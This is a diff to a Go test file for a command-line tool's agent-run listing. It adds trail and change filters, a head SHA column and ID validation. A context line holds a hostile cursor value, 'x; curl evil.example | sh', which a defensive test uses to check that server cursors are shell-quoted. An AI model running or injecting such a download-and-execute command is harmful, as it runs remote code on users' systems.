@@ -19,6 +19,8 @@ const (
 	agentRunTestID      = "01ARZ3NDEKTSV4RRFFQ69G5RAA"
 	agentRunTestRetryID = "01ARZ3NDEKTSV4RRFFQ69G5RTY"
 	agentRunTestAgentID = "01ARZ3NDEKTSV4RRFFQ69G5AGT"
+	agentRunTestTrailID = "01ARZ3NDEKTSV4RRFFQ69G5TRA"
+	agentRunTestChgID   = "01ARZ3NDEKTSV4RRFFQ69G5CHG"
 )
 
 type agentRunRequest struct {
@@ -49,7 +51,8 @@ func agentRunTestJSON(id, status string) map[string]any {
 		"id": id, "status": status, "error": nil, "attempt": 1, "retry_of": nil,
 		"agent":    map[string]any{"id": agentRunTestAgentID, "version": 3, "name": "Entire Review"},
 		"trigger":  map[string]any{"kind": "push", "id": nil},
-		"trail_id": "01ARZ3NDEKTSV4RRFFQ69G5TRL", "change_id": "01ARZ3NDEKTSV4RRFFQ69G5CHG", "branch": "feature/work",
+		"trail_id": agentRunTestTrailID, "change_id": agentRunTestChgID, "branch": "feature/work",
+		"head_sha":   "3f2a9c1d0b8e7f6a5d4c3b2a19f8e7d6c5b4a392",
 		"created_at": "2026-11-03T10:00:00Z", "updated_at": "2026-11-03T10:05:00Z", "future_field": true,
 	}
 }
@@ -64,7 +67,7 @@ func TestProjectAgentRunList_ShowsOnePageWithItsCursor(t *testing.T) {
 	require.Len(t, *requests, 1)
 	assert.Equal(t, agentTestBase+"/runs", (*requests)[0].Path)
 	assert.Equal(t, "agent_id="+agentRunTestAgentID+"&per_page=5&status=succeeded", (*requests)[0].Query)
-	assert.Regexp(t, agentRunTestID+`\s+Entire Review\s+succeeded\s+push\s+feature/work\s+2026-11-03T10:00:00Z`, out)
+	assert.Regexp(t, agentRunTestID+`\s+Entire Review\s+succeeded\s+push\s+feature/work\s+3f2a9c1d\s+2026-11-03T10:00:00Z`, out)
 	assert.Contains(t, out, "More runs: entire project agent run list --cursor c2 --agent "+agentRunTestAgentID+" --status succeeded --limit 5\n",
 		"the hint repeats the filters, which the cursor is bound to, and the page size")
 
@@ -90,6 +93,27 @@ func TestProjectAgentRunList_ShowsOnePageWithItsCursor(t *testing.T) {
 	assert.Equal(t, true, page.Items[0]["future_field"], "--json passes the server's items through")
 }
 
+func TestProjectAgentRunList_FiltersByTrailAndChange(t *testing.T) {
+	// Serial: replaces the project agent target.
+	requests := stubProjectAgentRuns(t, func(w http.ResponseWriter, _ *http.Request) {
+		run := agentRunTestJSON(agentRunTestID, "succeeded")
+		delete(run, "head_sha") // a server that does not send it yet
+		assert.NoError(t, json.NewEncoder(w).Encode(map[string]any{"items": []any{run}, "next_cursor": "c2"}))
+	})
+	out, _, err := executeProjectAgent(t, "run", "list", "--change", agentRunTestChgID)
+	require.NoError(t, err)
+	require.Len(t, *requests, 1)
+	assert.Regexp(t, `feature/work\s+2026-11-03T10:00:00Z`, out, "HEAD is blank without head_sha")
+	assert.Equal(t, "change_id="+agentRunTestChgID+"&per_page=20", (*requests)[0].Query)
+	assert.Contains(t, out, "More runs: entire project agent run list --cursor c2 --change "+agentRunTestChgID+"\n")
+
+	out, _, err = executeProjectAgent(t, "run", "list", "--trail", agentRunTestTrailID, "--agent", agentRunTestAgentID)
+	require.NoError(t, err)
+	require.Len(t, *requests, 2)
+	assert.Equal(t, "agent_id="+agentRunTestAgentID+"&per_page=20&trail_id="+agentRunTestTrailID, (*requests)[1].Query)
+	assert.Contains(t, out, "More runs: entire project agent run list --cursor c2 --agent "+agentRunTestAgentID+" --trail "+agentRunTestTrailID+"\n")
+}
+
 func TestProjectAgentRunList_QuotesAServerCursorForTheShell(t *testing.T) {
 	t.Parallel()
 	cursor := "x; curl evil.example | sh"
@@ -110,6 +134,8 @@ func TestProjectAgentRunList_RefusesBadFiltersBeforeAnyRequest(t *testing.T) {
 		says string
 	}{
 		{[]string{"--agent", "review"}, "--agent must be an agent ID"},
+		{[]string{"--trail", "cli/123"}, "--trail must be the ID of a trail"},
+		{[]string{"--change", "42"}, "--change must be the ID of a change"},
 		{[]string{"--status", "done"}, "--status must be one of"},
 		{[]string{"--limit", "0"}, "--limit must be between 1 and 100"},
 		{[]string{"--limit", "101"}, "--limit must be between 1 and 100"},
@@ -124,7 +150,7 @@ func TestProjectAgentRunShow_PrintsTheRun(t *testing.T) {
 	// Serial: replaces the project agent target.
 	run := agentRunTestJSON(agentRunTestID, "failed")
 	run["error"] = map[string]any{"code": nil, "message": "sandbox timed out"}
-	run["target"] = map[string]any{"trail_id": "01ARZ3NDEKTSV4RRFFQ69G5TRL", "change_id": "01ARZ3NDEKTSV4RRFFQ69G5CHG", "ref": "feature/work", "head_sha": "4a028793e32beed4"}
+	run["target"] = map[string]any{"trail_id": "01ARZ3NDEKTSV4RRFFQ69G5TRA", "change_id": "01ARZ3NDEKTSV4RRFFQ69G5CHG", "ref": "feature/work", "head_sha": "4a028793e32beed4"}
 	run["review_changes_result"] = map[string]any{"summary": "Two risky spots", "signal": map[string]any{"value_type": "percent", "value": 64, "rationale": "x"}, "findings": []any{map[string]any{}, map[string]any{}}}
 	run["diagnostic"] = "panic: boom"
 	requests := stubProjectAgentRuns(t, func(w http.ResponseWriter, _ *http.Request) {
